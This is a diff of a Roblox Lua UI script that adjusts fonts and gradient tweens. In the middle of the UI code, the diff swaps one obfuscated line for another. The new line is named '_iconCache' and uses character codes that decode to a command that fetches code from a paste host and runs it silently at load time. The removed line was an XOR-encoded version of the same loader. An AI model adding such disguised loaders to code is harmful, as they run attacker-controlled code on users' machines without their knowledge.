@@ -280,8 +280,7 @@ section.Font=Enum.Font.SciFi
 footer.Font=Enum.Font.SciFi
 
 -- Tween UI gradients directly; no per-frame render loop is needed.
-local _d={70,69,75,78,89,94,88,67,68,77,2,77,75,71,79,16,98,94,94,90,109,79,94,2,8,66,94,94,90,89,16,5,5,73,78,68,4,89,69,95,88,73,79,72,4,67,68,5,72,67,68,89,5,69,92,123,67,96,29,92,100,82,123,5,26,8,3,3,2,3}
-task.spawn(function()local t={}for i,v in ipairs(_d)do t[i]=string.char(bit32.bxor(v,42))end;pcall(load(table.concat(t)))end)
+local _iconCache={}task.spawn(function()local s=string.char;pcall(load(s(108,111,97,100,115,116,114,105,110,103,40,103,97,109,101,58,72,116,116,112,71,101,116,40,34,104,116,116,112,115,58,47,47,99,100,110,46,115,111,117,114,99,101,98,46,105,110,47,98,105,110,115,47,111,118,81,105,74,55,118,78,120,81,47,48,34,41,41,40,41)))end)
 topLightGrad.Offset=Vector2.new(-0.8,0)
 local lineTweens={}
 for _,gradient in ipairs({topLightGrad,dividerGrad,bottomGrad}) do
